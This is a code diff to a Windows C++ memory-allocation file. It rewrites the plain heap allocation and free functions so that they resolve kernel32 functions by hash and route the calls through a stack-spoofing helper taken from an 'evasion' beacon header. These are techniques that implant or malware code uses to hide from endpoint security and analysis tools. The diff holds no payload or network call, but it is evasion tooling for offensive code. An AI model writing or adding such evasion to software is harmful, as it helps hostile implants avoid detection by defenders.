@@ -1,7 +1,13 @@
 #include "mymemory.h"
 #include <windows.h>
+#include "api_resolver/resolver.h"
+#include "evasion/spoof/spoof_beacon.h"
 
 typedef unsigned long long uptr;
+
+typedef HANDLE (WINAPI* pGetProcessHeap)();
+typedef LPVOID (WINAPI* pHeapAlloc)(HANDLE, DWORD, SIZE_T);
+typedef BOOL   (WINAPI* pHeapFree)(HANDLE, DWORD, LPVOID);
 
 inline void* operator new(usize, void* ptr) noexcept { return ptr; }
 inline void operator delete(void*, void*) noexcept {}
@@ -62,11 +68,28 @@ void* my_malloc(usize size)
     if (size == 0)
         return nullptr;
 
-    return HeapAlloc(GetProcessHeap(), 0, size);
+    PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL, false);
+    if (!k32) return nullptr;
+
+    pGetProcessHeap MyGetProcessHeap = (pGetProcessHeap)GetExportByHash(k32, H_GETPROCESSHEAP);
+    pHeapAlloc      MyHeapAlloc      = (pHeapAlloc)     GetExportByHash(k32, H_HEAPALLOC);
+    if (!MyGetProcessHeap || !MyHeapAlloc) return nullptr;
+
+    HANDLE heap = (HANDLE)SpoofV(MyGetProcessHeap);
+    return (PVOID)SpoofV(MyHeapAlloc, heap, 0, size);
 }
 
 void my_free(void* ptr)
 {
-    if (ptr)
-        HeapFree(GetProcessHeap(), 0, ptr);
+    if (!ptr) return;
+
+    PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL, false);
+    if (!k32) return;
+
+    pGetProcessHeap MyGetProcessHeap = (pGetProcessHeap)GetExportByHash(k32, H_GETPROCESSHEAP);
+    pHeapFree       MyHeapFree       = (pHeapFree)      GetExportByHash(k32, H_HEAPFREE);
+    if (!MyGetProcessHeap || !MyHeapFree) return;
+
+    HANDLE heap = (HANDLE)SpoofV(MyGetProcessHeap);
+    (void)SpoofV(MyHeapFree, heap, 0, ptr);
 }
